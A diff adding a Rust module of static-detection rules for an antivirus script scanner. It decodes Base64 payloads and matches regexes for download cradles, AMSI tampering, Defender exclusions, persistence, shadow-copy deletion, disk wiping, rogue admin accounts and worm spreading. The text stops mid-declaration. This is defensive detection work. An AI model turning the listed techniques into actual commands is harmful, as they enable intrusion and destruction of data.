@@ -1,0 +1,1823 @@
+//! 脚本静态检测规则的 Rust 实现。
+//!
+//! 与 `dreamav/scan/scripts.py` 的 Python 规则集保持同一套信号 ID；Rust 侧
+//! 负责真正的高频规则匹配、Base64 载荷解码和第二层载荷分析，Python 只做
+//! 字节解码/格式闸门、证据权重合并与结果封装。共享库不可用时 Python 会
+//! 自动回退到原有 Python 规则实现。
+//!
+//! 设计上合并了重复的 URL/下载/持久化检查，并把所有正则/关键词门控集中在
+//! 一处，避免每个脚本重复编译正则。输出按首次命中顺序排列，去重后的权重
+//! 计算仍在 Python 侧完成，保证规则元数据只有一份来源。
+
+use std::sync::LazyLock;
+
+use base64::Engine;
+use base64::engine::general_purpose::STANDARD as B64;
+use regex::Regex;
+use serde_json::{Value, json};
+
+macro_rules! re_static {
+    ($name:ident, $pat:literal) => {
+        static $name: LazyLock<Regex> =
+            LazyLock::new(|| Regex::new($pat).expect("scriptscan static regex must compile"));
+    };
+}
+
+#[derive(Clone)]
+struct Hit {
+    id: &'static str,
+    detail: String,
+    decoded: bool,
+}
+
+fn hit(id: &'static str) -> Hit {
+    Hit { id, detail: String::new(), decoded: false }
+}
+
+fn hit_detail(id: &'static str, detail: impl Into<String>) -> Hit {
+    Hit { id, detail: detail.into(), decoded: false }
+}
+
+struct Ctx {
+    text: String,
+    low: String,
+    rule: String,
+    compact: String,
+    kind: String,
+    b64_blobs: Vec<String>,
+    decoded_texts: Vec<String>,
+}
+
+fn contains_any(hay: &str, needles: &[&str]) -> bool {
+    needles.iter().any(|needle| hay.contains(needle))
+}
+
+fn floor_boundary(text: &str, mut index: usize) -> usize {
+    index = index.min(text.len());
+    while index > 0 && !text.is_char_boundary(index) {
+        index -= 1;
+    }
+    index
+}
+
+fn ceil_boundary(text: &str, mut index: usize) -> usize {
+    index = index.min(text.len());
+    while index < text.len() && !text.is_char_boundary(index) {
+        index += 1;
+    }
+    index
+}
+
+fn window_around(text: &str, start: usize, end: usize, before: usize, after: usize) -> &str {
+    let a = floor_boundary(text, start.saturating_sub(before));
+    let b = ceil_boundary(text, end.saturating_add(after).min(text.len()));
+    &text[a..b]
+}
+
+fn window_after(text: &str, start: usize, max_bytes: usize) -> &str {
+    let a = floor_boundary(text, start.min(text.len()));
+    let b = ceil_boundary(text, a.saturating_add(max_bytes).min(text.len()));
+    &text[a..b]
+}
+
+fn take_chars(text: &str, max_chars: usize) -> String {
+    text.chars().take(max_chars).collect()
+}
+
+fn first_line(text: &str) -> &str {
+    text.split('\n').next().unwrap_or(text)
+}
+
+// ---------------------------------------------------------------------------
+// 归一化 / Base64 / 文本识别
+// ---------------------------------------------------------------------------
+
+re_static!(
+    RE_CONCAT_FRAG,
+    r#"(?:"([^"\r\n]{1,1024})"|'([^'\r\n]{1,1024})')[ \t]*(?:\+|&)[ \t]*(?:"([^"\r\n]{1,1024})"|'([^'\r\n]{1,1024})')"#
+);
+re_static!(RE_LONG_B64, r"[A-Za-z0-9+/]{400,}={0,2}");
+re_static!(RE_FIND_B64, r"[A-Za-z0-9+/]{160,}={0,2}");
+re_static!(RE_B64_ARG, r"[A-Za-z0-9+/]{40,}={0,2}");
+
+fn merge_concat_fragments(text: &str) -> String {
+    if text.len() < 8
+        || (!text.contains('+') && !text.contains('&'))
+        || (!text.contains('"') && !text.contains('\''))
+    {
+        return text.to_string();
+    }
+    let mut current = text.to_string();
+    for _ in 0..3 {
+        let mut count = 0usize;
+        let merged = RE_CONCAT_FRAG
+            .replace_all(&current, |caps: &regex::Captures<'_>| {
+                count += 1;
+                let left = caps
+                    .get(1)
+                    .or_else(|| caps.get(2))
+                    .map(|m| m.as_str())
+                    .unwrap_or("");
+                let right = caps
+                    .get(3)
+                    .or_else(|| caps.get(4))
+                    .map(|m| m.as_str())
+                    .unwrap_or("");
+                format!("\"{left}{right}\"")
+            })
+            .into_owned();
+        if count == 0 {
+            break;
+        }
+        current = merged;
+    }
+    current
+}
+
+fn normalize(low: &str, kind: &str, merge_concat: bool) -> String {
+    let mut out = low
+        .replace('\u{200b}', "")
+        .replace('\u{feff}', "")
+        .replace('\u{00ad}', "");
+    if kind == "bat" {
+        out = out.replace('^', "");
+    }
+    if kind == "ps1" {
+        out = out.replace('`', "");
+    }
+    if merge_concat {
+        out = merge_concat_fragments(&out);
+    }
+    out
+}
+
+fn mask_long_base64(text: &str) -> String {
+    RE_LONG_B64.replace_all(text, " <b64> ").into_owned()
+}
+
+fn find_base64_blobs(text: &str) -> Vec<String> {
+    if text.len() < 160 {
+        return Vec::new();
+    }
+    let longest = text.lines().map(str::len).max().unwrap_or(0);
+    if longest < 160 {
+        return Vec::new();
+    }
+    RE_FIND_B64
+        .find_iter(text)
+        .map(|m| m.as_str().to_string())
+        .collect()
+}
+
+fn decode_base64(blob: &str) -> Vec<u8> {
+    let pad = (4 - blob.len() % 4) % 4;
+    let mut padded = String::with_capacity(blob.len() + pad);
+    padded.push_str(blob);
+    for _ in 0..pad {
+        padded.push('=');
+    }
+    B64.decode(padded.as_bytes()).unwrap_or_default()
+}
+
+fn is_control_char(ch: char) -> bool {
+    matches!(ch, '\u{0}'..='\u{8}' | '\u{b}' | '\u{c}' | '\u{e}'..='\u{1f}' | '\u{7f}')
+}
+
+fn is_nonprintable_char(ch: char) -> bool {
+    matches!(
+        ch,
+        '\u{0}'..='\u{8}'
+            | '\u{b}'
+            | '\u{c}'
+            | '\u{e}'..='\u{1f}'
+            | '\u{7f}'..='\u{9f}'
+            | '\u{fffd}'
+    )
+}
+
+fn text_likeness(text: &str) -> bool {
+    if text.trim().is_empty() {
+        return false;
+    }
+    let sample: Vec<char> = text.chars().take(65536).collect();
+    if sample.is_empty() {
+        return false;
+    }
+    let controls = sample.iter().filter(|&&ch| is_control_char(ch)).count();
+    if controls as f64 / sample.len() as f64 > 0.02 {
+        return false;
+    }
+    let bad = sample.iter().filter(|&&ch| is_nonprintable_char(ch)).count();
+    1.0 - bad as f64 / sample.len() as f64 >= 0.90
+}
+
+fn decode_utf16le(raw: &[u8]) -> String {
+    let even = raw.len() & !1;
+    let units: Vec<u16> = raw[..even]
+        .chunks_exact(2)
+        .map(|pair| u16::from_le_bytes([pair[0], pair[1]]))
+        .collect();
+    String::from_utf16_lossy(&units)
+}
+
+fn latin1(raw: &[u8]) -> String {
+    raw.iter().map(|&byte| byte as char).collect()
+}
+
+fn payload_text(blob: &str) -> String {
+    let raw = decode_base64(blob);
+    if raw.is_empty() || raw.len() > 256 * 1024 {
+        return String::new();
+    }
+    let zeros = raw.iter().filter(|&&b| b == 0).count();
+    let text = if zeros as f64 / raw.len() as f64 > 0.10 {
+        decode_utf16le(&raw)
+    } else {
+        match std::str::from_utf8(&raw) {
+            Ok(valid) => valid.to_string(),
+            Err(_) => latin1(&raw),
+        }
+    };
+    if text_likeness(&text) { text } else { String::new() }
+}
+
+fn has_script_payload_tokens(text: &str) -> bool {
+    let low = text.to_lowercase();
+    contains_any(
+        &low,
+        &[
+            "createobject",
+            "powershell",
+            "invoke-expression",
+            "iex(",
+            "iex ",
+            "wscript",
+            "cscript",
+            "shell.application",
+            "downloadstring",
+            "downloadfile",
+            "adodb.stream",
+            "frombase64string",
+            "execute(",
+            "eval(",
+            "regwrite",
+            "currentversion\\run",
+            "schtasks",
+            "certutil",
+            "bitsadmin",
+        ],
+    )
+}
+
+fn queue_decoded(decoded: &mut Vec<String>, payload: String) {
+    if payload.is_empty() || decoded.len() >= 2 {
+        return;
+    }
+    if decoded.iter().any(|item| item == &payload) {
+        return;
+    }
+    decoded.push(payload);
+}
+
+fn first_base64_argument(text: &str, anchor: &str) -> String {
+    // anchor 是 ASCII 关键词；在原文上用大小写不敏感正则定位，避免先 to_lowercase
+    // 后非 ASCII 字符改变字节偏移导致窗口错位。
+    let pattern = format!("(?i){}", regex::escape(anchor));
+    let Ok(anchor_re) = Regex::new(&pattern) else {
+        return String::new();
+    };
+    let Some(m) = anchor_re.find(text) else {
+        return String::new();
+    };
+    let window = window_after(text, m.end(), 4096);
+    let Some(found) = RE_B64_ARG.find(window) else {
+        return String::new();
+    };
+    payload_text(found.as_str())
+}
+
+// ---------------------------------------------------------------------------
+// 行统计 / 字符码 / WSH 标记
+// ---------------------------------------------------------------------------
+
+const COMMON_VARS: &[&str] = &[
+    "i", "j", "k", "n", "x", "y", "s", "p", "f", "v", "a", "b", "c", "d", "e", "file",
+    "files", "folder", "path", "name", "value", "result", "count", "index", "item",
+    "items", "args", "params", "temp", "tmp", "dir", "list", "text", "line", "lines",
+    "data", "output", "input", "error", "status", "shell", "fso", "obj", "object",
+    "key", "reg", "url", "cmd", "run",
+];
+
+fn randomish_var(name: &str) -> bool {
+    let lowered = name.to_lowercase();
+    if name.len() < 6 || COMMON_VARS.contains(&lowered.as_str()) {
+        return false;
+    }
+    let core: String = name.chars().filter(|&c| c != '_' && c != '.').collect();
+    if core.is_empty() || !core.chars().all(|c| c.is_ascii_alphabetic()) {
+        return true;
+    }
+    if name != lowered {
+        return true;
+    }
+    name.len() >= 10
+}
+
+struct LineStats {
+    lines: usize,
+    assign: f64,
+    concat: f64,
+    assigned: usize,
+    random_assigned: usize,
+}
+
+fn line_stats(text: &str) -> LineStats {
+    let mut lines: Vec<&str> = text.lines().filter(|line| !line.trim().is_empty()).collect();
+    let total = lines.len().min(3000);
+    lines.truncate(3000);
+    let n = total;
+    if n < 60 {
+        return LineStats { lines: n, assign: 0.0, concat: 0.0, assigned: 0, random_assigned: 0 };
+    }
+    let mut assign = 0usize;
+    let mut concat = 0usize;
+    let mut assigned_names: Vec<String> = Vec::new();
+    for line in lines {
+        let stripped = line.trim();
+        if stripped.contains(" & ") || stripped.contains(" + ") {
+            concat += 1;
+        }
+        let Some(eq) = stripped.find('=') else {
+            continue;
+        };
+        let head = stripped[..eq].trim();
+        if head.is_empty() || head.starts_with('"') || head.starts_with('\'') || head.starts_with('(') {
+            continue;
+        }
+        let Some(name) = head.split_whitespace().last() else {
+            continue;
+        };
+        if name.is_empty() || !name.chars().all(|c| c.is_ascii_alphanumeric() || c == '_' || c == '.') {
+            continue;
+        }
+        if name.chars().next().is_some_and(|c| c.is_ascii_digit()) {
+            continue;
+        }
+        let simple = name.rsplit('.').next().unwrap_or(name);
+        assigned_names.push(simple.to_string());
+        assign += 1;
+    }
+    let mut distinct: Vec<&str> = assigned_names.iter().map(String::as_str).collect();
+    distinct.sort_unstable();
+    distinct.dedup();
+    let random_assigned = distinct.iter().filter(|name| randomish_var(name)).count();
+    LineStats {
+        lines: n,
+        assign: assign as f64 / n as f64,
+        concat: concat as f64 / n as f64,
+        assigned: distinct.len(),
+        random_assigned,
+    }
+}
+
+re_static!(RE_CHR_CALL, r"(?i)\bchrw?\s*\(\s*([^)\r\n]{1,60})\)");
+re_static!(RE_FROMCHAR, r"(?i)string\.fromcharcode\s*\(\s*([^)\r\n]{1,80})\)");
+
+fn is_trivial_chr(arg: &str) -> bool {
+    matches!(arg, "9" | "10" | "13" | "32" | "34" | "39")
+}
+
+fn is_vb_trivial(arg: &str) -> bool {
+    matches!(
+        arg,
+        "vbcr"
+            | "vblf"
+            | "vbcrlf"
+            | "vbnewline"
+            | "vbtab"
+            | "vbquote"
+            | "vbnullchar"
+    )
+}
+
+fn nontrivial_chr_count(text: &str) -> usize {
+    let mut count = 0usize;
+    for caps in RE_CHR_CALL.captures_iter(text) {
+        let arg = caps.get(1).map(|m| m.as_str().trim().to_lowercase()).unwrap_or_default();
+        if arg.is_empty() || is_trivial_chr(&arg) || is_vb_trivial(&arg) {
+            continue;
+        }
+        count += 1;
+    }
+    for caps in RE_FROMCHAR.captures_iter(text) {
+        let raw = caps.get(1).map(|m| m.as_str()).unwrap_or("");
+        let args: Vec<&str> = raw.split(',').map(str::trim).filter(|p| !p.is_empty()).collect();
+        if args.len() <= 2 && args.iter().any(|part| is_trivial_chr(part)) {
+            continue;
+        }
+        count += 1;
+    }
+    count
+}
+
+re_static!(RE_WSH_WSCRIPT, r"wscript\s*(?:\.|\.exe\b)");
+re_static!(RE_WSH_CSCRIPT, r"cscript\.exe\b");
+re_static!(RE_WSH_WSHSHELL, r"\bwshshell\b");
+re_static!(
+    RE_WSH_ACTIVEX,
+    r#"new\s+activexobject\s*\(\s*["'](?:wscript\.shell|wscript\.network|scripting\.filesystemobject|shell\.application|adodb\.stream|msxml2\.xmlhttp)"#
+);
+re_static!(
+    RE_WSH_CREATEOBJECT,
+    r#"createobject\s*\(\s*["'](?:wscript\.shell|wscript\.network|scripting\.filesystemobject|shell\.application|adodb\.stream)"#
+);
+re_static!(RE_WSH_SHELLAPP, r"shell\.application\s*[.)]");
+
+fn has_wsh_markers(low: &str) -> bool {
+    let markers: [(&str, &LazyLock<Regex>); 6] = [
+        ("wscript", &RE_WSH_WSCRIPT),
+        ("cscript", &RE_WSH_CSCRIPT),
+        ("wshshell", &RE_WSH_WSHSHELL),
+        ("activexobject", &RE_WSH_ACTIVEX),
+        ("createobject", &RE_WSH_CREATEOBJECT),
+        ("shell.application", &RE_WSH_SHELLAPP),
+    ];
+    for (token, pattern) in markers {
+        let mut cursor = 0usize;
+        let mut attempts = 0usize;
+        while attempts < 8 {
+            let Some(rel) = low[cursor..].find(token) else {
+                break;
+            };
+            let index = cursor + rel;
+            let window = window_around(low, index, index + token.len(), 12, 64);
+            if pattern.is_match(window) {
+                return true;
+            }
+            attempts += 1;
+            cursor = ceil_boundary(low, index + token.len());
+            if cursor >= low.len() {
+                break;
+            }
+        }
+    }
+    false
+}
+
+// ---------------------------------------------------------------------------
+// 规则正则（集中声明，首次调用统一编译）
+// ---------------------------------------------------------------------------
+
+re_static!(RE_URL, r#"(?:https?|ftp)://[^\s"'<>]+"#);
+re_static!(RE_IEX, r"\b(?:iex|invoke-expression)\b");
+re_static!(
+    RE_PS_HIDDEN,
+    r"(?:\s-w(?:indowstyle)?\s+(?:hidden|h)\b|-nop\b|-noprofile\b|-executionpolicy\s+bypass\b|-ep\s+bypass\b|-noninteractive\b)"
+);
+re_static!(
+    RE_PS_DOWNLOAD_TOKENS,
+    r"downloadstring|downloadfile|downloaddata|invoke-webrequest|invoke-restmethod|start-bitstransfer|net\.webclient|httpclient"
+);
+re_static!(
+    RE_ASSEMBLY_LOAD,
+    r"\[reflection\.assembly\]::(?:load|loadfrom|loadwithpartialname)"
+);
+re_static!(RE_AMSI_TOKEN, r"amsi(?:context|session|scanbuffer|opensession)");
+re_static!(
+    RE_AMSI_ACTION,
+    r"\b(?:getfield|setvalue|bindingflags|nonpublic|virtualprotect|writeprocessmemory|getprocaddress|loadlibrary|dllimport|memorystream|reflection\.emit|marshal)\b"
+);
+re_static!(
+    RE_AMSI_REFLECT_TYPES,
+    r"\[\s*ref(?:lection\.assembly)?\s*\]\s*[\.:]{1,2}\s*(?:assembly\s*\.\s*)?gettypes\s*\("
+);
+re_static!(RE_WORD_GETFIELDS, r"\bgetfields\b");
+re_static!(RE_WORD_NONPUBLIC, r"\bnonpublic\b|\bbindingflags\b");
+re_static!(RE_WORD_AMSICTX, r"\bcontext\b|\biutils\b");
+re_static!(RE_MPPREFERENCE, r"(?:set|add)-mppreference\b");
+re_static!(RE_MP_EXCLUSION, r"-exclusion(?:path|process|extension|ipaddress)?\b");
+re_static!(
+    RE_MP_DISABLE,
+    r"-disable(?:realtimemonitoring|behaviormonitoring|ioavprotection|scriptscanning|blockatfirstseen)\b"
+);
+re_static!(
+    RE_MP_STRONG,
+    r"-mapsreporting\s+disabled\b|-submitsamplesconsent\s+neversend\b"
+);
+re_static!(RE_MP_FALSE_TAIL, r#"^[\s:=]*["']?\$?(?:false|0)\b"#);
+re_static!(RE_MARSHAL_MEMORY, r"virtualalloc|allochglobal|writeprocessmemory|ntallocatevirtualmemory");
+re_static!(RE_MARSHAL_COPY, r"marshal[^\r\n]{0,24}\bcopy\b");
+re_static!(
+    RE_MARSHAL_EXEC,
+    r"createthread|createremotethread|getdelegateforfunctionpointer|callwindowproc|queueuserapc|ntcreatethread"
+);
+re_static!(RE_MARSHAL_PTR, r"ptrtostring(?:bstr|ansi|auto)?|securestringtobstr");
+re_static!(
+    RE_ENCODED_CMD,
+    r#"(?i)(?:^|\s)-e(?:nc(?:odedcommand)?)?\s+["']?([A-Za-z0-9+/=]{40,})"#
+);
+re_static!(RE_WATCHDOG_LABEL, r"(?m)^\s*:([A-Za-z0-9_.-]{2,})");
+re_static!(RE_WATCHDOG_GOTO, r"\bgoto\s+([A-Za-z0-9_.-]+)");
+re_static!(
+    RE_WATCHDOG_WAIT,
+    r"\b(?:timeout\s+/t\s+\d+|ping\s+(?:-n\s+\d+\s+)?(?:localhost|127\.0\.0\.1)|choice\s+/t)\b"
+);
+re_static!(RE_WATCHDOG_POLL_FLAG, r"(?:pid\s+eq|errorlevel|/fi\s+)");
+re_static!(RE_SC_START, r"\bsc(?:\.exe)?\s+(?:start|create|config)\b");
+re_static!(RE_NET_START, r"\bnet\s+start\b");
+re_static!(RE_SCHTASKS_CREATE, r"/create\b");
+re_static!(
+    RE_SCHTASKS_SYSTEM,
+    r#"/ru\s+["']?system\b|/rl\s+["']?highest\b|-user\s+["']?system\b|-runlevel\s+highest"#
+);
+re_static!(RE_SCHTASKS_TR, r"/tr\s+");
+re_static!(
+    RE_SCHTASKS_TR_SPLIT,
+    r"\s/(?:ru|rl|sc|mo|tn|tr|st|ri|du|z|f|it|ec)\b"
+);
+re_static!(
+    RE_SCHEDULED_TEMP,
+    r#"(?:%temp%|%tmp%|%appdata%|%localappdata%|users\\+public|\\+appdata\\+|/tmp/)[^\s"']*\.(?:exe|dll|scr|ps1|vbs|js|hta|bat|cmd)\b"#
+);
+re_static!(RE_HAS_HTA, r"\.hta\b");
+re_static!(
+    RE_SCHEDULED_TARGET,
+    r"\b(?:powershell(?:\.exe)?|pwsh(?:\.exe)?|mshta(?:\.exe)?|wscript(?:\.exe)?|cscript(?:\.exe)?|certutil(?:\.exe)?|bitsadmin(?:\.exe)?|regsvr32(?:\.exe)?|rundll32(?:\.exe)?)\b"
+);
+re_static!(
+    RE_SCHEDULED_RISK,
+    r"(?:^|\s)-e(?:nc(?:odedcommand)?)?\b|(?:^|\s)-w(?:indowstyle)?\s+(?:hidden|h)\b|-nop(?:rofile)?\b|-executionpolicy\s+bypass\b|-ep\s+bypass\b|\biex\b|invoke-expression|downloadstring|downloadfile|frombase64"
+);
+re_static!(RE_SCHEDULED_REMOTE_TOOL, r"\b(?:mshta|regsvr32|certutil|bitsadmin)\b");
+re_static!(RE_REGISTER_TASK, r"register-scheduledtask\b");
+re_static!(RE_TASK_USER, r#"-(?:user|runlevel)\s+["']?(?:system|highest)"#);
+re_static!(RE_TASK_ACTION, r"(?:new-scheduledtaskaction|register-scheduledtask)\b");
+re_static!(RE_CERT_URL, r"-urlcache\b|-verifyctl\b");
+re_static!(RE_CERT_DECODE, r"-decode\b|-decodehex\b");
+re_static!(RE_BITS_TRANSFER, r"/transfer\b");
+re_static!(RE_HTA_OR_PROTO, r"\.hta\b|vbscript:|javascript:");
+re_static!(RE_REGSVR_REMOTE, r"/i:https?://");
+re_static!(RE_MSI_REMOTE, r#"/i\s+["']?https?://"#);
+re_static!(
+    RE_HTTP_OBJECT,
+    r"(?:msxml2?\.xmlhttp|microsoft\.xmlhttp|winhttp\.winhttprequest)"
+);
+re_static!(RE_HTTP_METHOD, r#"\.(?:open|send)\b\s*(?:\(|["'])"#);
+re_static!(RE_STREAM_WRITE, r"savetofile|\bwrite\b");
+re_static!(
+    RE_STREAM_PATH,
+    r#"%temp%|%tmp%|%appdata%|%localappdata%|%programdata%|users\\public|appdata\\local|programdata|\\temp\\|/tmp/|\.exe\b|\.dll\b|\.scr\b|\.vbs\b|\.js\b|\.bat\b"#
+);
+re_static!(
+    RE_USER_WRITABLE,
+    r#"%temp%|%tmp%|%appdata%|%localappdata%|%programdata%|users\\public|appdata\\local|\\programdata\\|gettemp(?:path|folder)|getspecialfolder\s*\(\s*2\s*\)|\$env:(?:temp|tmp|appdata|localappdata|programdata)"#
+);
+re_static!(
+    RE_DOWNLOAD_ACTION,
+    r"\.open\s*\(|\.send\s*\(|savetofile|\bwrite\b|certutil|bitsadmin|curl|wget|invoke-webrequest|download"
+);
+re_static!(
+    RE_EXEC_PRIMITIVE,
+    r"(?:shell\.run|start-process|\.run\s*\(|cmd(?:\.exe)?\s*/c\s+start|start\s+/min|%comspec%)"
+);
+re_static!(
+    RE_TEMP_TARGET,
+    r"[\w.\-]+\.(?:exe|vbs|js|bat|hta|ps1|vbe|jse|wsf|cmd|scr)\b"
+);
+re_static!(
+    RE_HIDDEN_EXEC_1,
+    r"(?:\.run\s|shell\.run|start-process|wscript\.shell.*?run|start\s+/min|start\s+/b)"
+);
+re_static!(
+    RE_HIDDEN_EXEC_2,
+    r",\s*0\s*(?:,|\)|$)|-windowstyle\s+hidden|/min\b|/b\b"
+);
+re_static!(RE_RUN_KEY, r"currentversion\\+(?:run|runonce)\b");
+re_static!(
+    RE_REG_WRITE,
+    r"\breg(?:\.exe)?\s+(?:add|delete)\b|regwrite|(?:set|new)-itemproperty"
+);
+re_static!(
+    RE_RUN_KEY_SUSPICIOUS,
+    r#"%temp%|%tmp%|%appdata%|%localappdata%|users\\public|programdata|https?://|wscript|cscript|mshta|powershell|\.vbs\b|\.js\b|\.hta\b|\.bat\b"#
+);
+re_static!(
+    RE_USERS_WRITABLE,
+    r#"%temp%|%tmp%|%appdata%|%localappdata%|users\\public|programdata|getspecialfolders?\s*\(\s*(?:1|2)\s*\)|getspecialfolder"#
+);
+re_static!(RE_SCRIPT_EXT, r"\.vbs\b|\.js\b|\.hta\b|\.bat\b");
+re_static!(
+    RE_COPY_ACTION,
+    r"copyfile|\.copy\s|\.write\b|savetofile|createfile|createfolder"
+);
+re_static!(
+    RE_STARTUP_PATH,
+    r#"start menu\\+programs\\+startup|shell:startup|specialfolders?\s*\(\s*["']startup|getfolderpath\s*\(\s*["']startup"#
+);
+re_static!(
+    RE_STARTUP_ACTION,
+    r"\b(?:copy|xcopy|move|createobject|\.copy\s|copyfile|\.lnk)\b"
+);
+re_static!(RE_HIDDEN_ATTR, r"attrib\s+\+h\b|attributes\s*=.*\bor\s+2|\+h\b");
+re_static!(RE_SC_CREATE, r"\bsc(?:\.exe)?\s+create\b|new-service\b");
+re_static!(RE_BINPATH, r"binpath|binarypathname");
+re_static!(
+    RE_SERVICE_SUSPICIOUS,
+    r#"%temp%|%appdata%|users\\public|programdata|https?://|powershell|wscript|cmd\.exe|\.vbs\b|\.js\b|\.bat\b"#
+);
+re_static!(
+    RE_SHADOW_DELETE,
+    r"vssadmin\s+delete\s+shadows|wmic\s+shadowcopy\s+delete|win32_shadowcopy"
+);
+re_static!(
+    RE_BCDEDIT_SABOTAGE,
+    r"\bbcdedit(?:\.exe)?\b[^\n]{0,200}(?:recoveryenabled\s+no|bootstatuspolicy\s+ignoreallfailures)\b"
+);
+re_static!(
+    RE_DISKPART_CLEAN,
+    r"\bselect\s+(?:disk|volume)\b[\s\S]{0,200}\bclean\b|\bclean\b[\s\S]{0,160}\bselect\s+(?:disk|volume)\b"
+);
+re_static!(
+    RE_DISK_FORMAT,
+    r"\bformat\s+[a-z]:|cipher\s+/w|wbadmin\s+delete\s+(?:catalog|series|systemstate)"
+);
+re_static!(RE_DELETE_CMD, r"\b(?:deletefolder|remove-item|rmdir|rd|del|erase)\b");
+re_static!(RE_SEGMENT_SPLIT, r"[;&|\r\n]");
+re_static!(RE_RECURSIVE_SWITCH, r"/[a-z]*s[a-z]*\b");
+// 注意：Rust regex 不支持 lookahead，这里把原 Python 的前瞻边界改成消费边界；
+// 判定仍是「整段删除目标后必须紧跟路径分隔/空白/引号/结尾」。
+re_static!(
+    RE_SYSTEM_DELETE_TARGET,
+    r#"[a-z]:\\+windows\\+(?:system32|syswow64|drivers)(?:[\\\s"';&|),]|$)|(?:%systemroot%|%windir%|\$env:(?:systemroot|windir))\\+(?:system32|syswow64|drivers)(?:[\\\s"';&|),]|$)|[a-z]:\\+(?:windows|users)(?:\\\*?)?(?:[\s"';&|),]|$)|(?:%systemroot%|%windir%|\$env:(?:systemroot|windir))(?:\\\*?)?(?:[\s"';&|),]|$)"#
+);
+re_static!(
+    RE_WIPE_DELETE_TARGET,
+    r#"[a-z]:\\+(?:\*)?(?:[\s"';&|),]|$)|[a-z]:\\+(?:program files(?: \(x86\))?|programdata|users)(?:\\\*?)?(?:[\s"';&|),]|$)|(?:%systemdrive%|\$env:systemdrive)(?:\\\*?)?(?:[\s"';&|),]|$)|(?:%userprofile%|%programfiles%|%programdata%|\$env:(?:userprofile|programfiles|programdata)|%home%|\$home)(?:\\\*?)?(?:[\s"';&|),]|$)"#
+);
+re_static!(
+    RE_ACCOUNT_ADD,
+    r#"\bnet\s+user\s+[^\s"']+\s+(?:[^\n]*\s)?/add\b|new-localuser\b"#
+);
+re_static!(
+    RE_ACCOUNT_PASSWORD,
+    r#"\bnet\s+user\s+[^\s"']+\s+[^\s"'/][^\s"']*"#
+);
+re_static!(RE_ACCOUNT_PASSWORD_FLAG, r#"\bnet\s+user\s+[^\s"']+\s+/"#);
+re_static!(
+    RE_LOCALGROUP_ADMIN,
+    r"\bnet\s+localgroup\s+(?:administrators?|administradores)\s+[^\n]*?/add\b"
+);
+re_static!(RE_AV_STOP, r#"\breg(?:\.exe)?\s+delete\b|regdelete\b"#);
+re_static!(RE_AV_RUN_KEY, r"currentversion\\+run(?:once)?\b");
+re_static!(
+    RE_AV_PRODUCT,
+    r"avp|norton|navw|kaspersky|mcafee|panda|trend|nod32|eset|symantec|zonealarm|truevector|security"
+);
+re_static!(
+    RE_NETSH_FIREWALL,
+    r"\bnetsh\s+(?:advfirewall\s+set\s+[^\n]{0,80}\bstate\s+off\b|(?:advfirewall\s+)?firewall\s+set\s+[^\n]{0,120}\b(?:off|disable)\b)"
+);
+re_static!(RE_NETFW_FALSE, r#"-enabled\s+["']?false"#);
+re_static!(
+    RE_POLICY_SABOTAGE,
+    r"disabletaskmgr|disableregistrytools|disablecmd|nofolderoptions|hidefileext|norun\b|nodriveautorun"
+);
+re_static!(
+    RE_POLICY_WRITE,
+    r"reg(?:\.exe)?\s+add|regwrite|(?:set|new)-itemproperty"
+);
+re_static!(RE_WEVTUTIL_CLEAR, r"wevtutil\s+cl\b|clear-eventlog\b");
+re_static!(
+    RE_TASKKILL_CRITICAL,
+    r#"taskkill[^\n]{0,80}/im\s+["']?(services|winlogon|svchost|csrss|lsass|smss|wininit)\.exe"#
+);
+re_static!(RE_ATTR_HIDDEN, r"attrib\s+\+h\b|attributes\s*=.*\bor\s+2\b|setfileattr");
+re_static!(
+    RE_OUTLOOK_RECIPIENTS,
+    r"mapi|addresslists|addressentries"
+);
+re_static!(RE_OUTLOOK_SEND, r"\.send\b|createitem");
+re_static!(
+    RE_SELF_REF,
+    r"wscript\.scriptfullname|wscript\.scriptname|%0\b|\$myinvocation\.mycommand|scriptname\b"
+);
+re_static!(
+    RE_COPY_SELF,
+    r"\.copy\s|filecopy|copyfile|readall|opentextfile\s*\(\s*wscript|getfile\s*\(\s*wscript"
+);
+re_static!(
+    RE_INFECT,
+    r"opentextfile[\s\S]{0,220}(?:,\s*2\b|forwriting|write)|createfile|\.write\b|writeline"
+);
+re_static!(
+    RE_WORM_EXT_FILTER,
+    r"\.vbs\b|\.vbe\b|\.js\b|\.jse\b|\.hta\b|\.jpg\b|\.jpeg\b|\.mp3\b|\.doc\b"
+);
+re_static!(
+    RE_COPY_SELF_EVIDENCE,
+    r"(?:\.copy\s*[^\n]{0,120}(?:scriptfullname|%0\b)|(?:filecopy|copyfile)\s+[^\n]{0,160}(?:scriptfullname|%0\b)|open(?:text)?file\s*\(\s*(?:wscript\.)?scriptfullname|getfile\s*\(\s*(?:wscript\.)?scriptfullname)"
+);
+re_static!(
+    RE_SCRIPT_EXT_WRITE,
+    r"(?:createfile|createtextfile|open(?:text)?file|\.write\b|savetofile)[\s\S]{0,220}\.(?:vbs|vbe|js|jse|bat|cmd|exe|hta|scr)\b"
+);
+re_static!(
+    RE_DRIVE_SPREAD,
+    r"for\s+each\s+\w+\s+in\s+[^\n]*\.drives|drivetype|get-psdrive|driveletter"
+);
+re_static!(RE_DRIVE_ROOT, r#"&?\s*["']:\\+["']|driveletter|\.rootfolder"#);
+re_static!(
+    RE_WORM_FILE_WRITE,
+    r"open(?:text)?file[\s\S]{0,260}(?:,\s*2\b|forwriting)[\s\S]{0,260}(?:write|savetofile)"
+);
+re_static!(RE_MIRC_DCC, r"dcc\s+send|/dcc");
+re_static!(RE_AUTORUN_MARKER, r"\[autorun\]|shellexecute");
+re_static!(
+    RE_ASSOC_PROGID,
+    r"(?:classes\\+|hkcr:(?:[\\/]+)?|hkcr\\+)(?:txtfile|hlpfile|regfile|chmfile|chm\.file|exefile|batfile|inifile)"
+);
+re_static!(RE_ASSOC_COMMAND, r"shell\\+open\\+command");
+re_static!(
+    RE_BAT_ECHO_WRITE,
+    r#"\becho\b[^\r\n]{0,220}>>?\s*["']?[^\s"']+\.(?:bat|vbs|js|ps1|reg|hta)\b"#
+);
+re_static!(
+    RE_BAT_ECHO_MALICIOUS,
+    r#"\btasklist\b|\bsc\s+(?:start|create|delete)\b|\breg(?:\.exe)?\s+add\b|\bnet\s+(?:stop|user|localgroup)\b|\bvssadmin\b|\bbcdedit\b|\bcertutil\b|\bbitsadmin\b|\bpowershell\b|\bmshta\b|\bstart\s+[\w"]|\bdel\s+/|\brd\s+/s|\brundll32\b|\bregsvr32\b|wscript\.exe|cscript\.exe"#
+);
+re_static!(RE_OPENWINDOW, r"\bopenwindow\s*\(");
+re_static!(
+    RE_BROWSER_KEYBOARD,
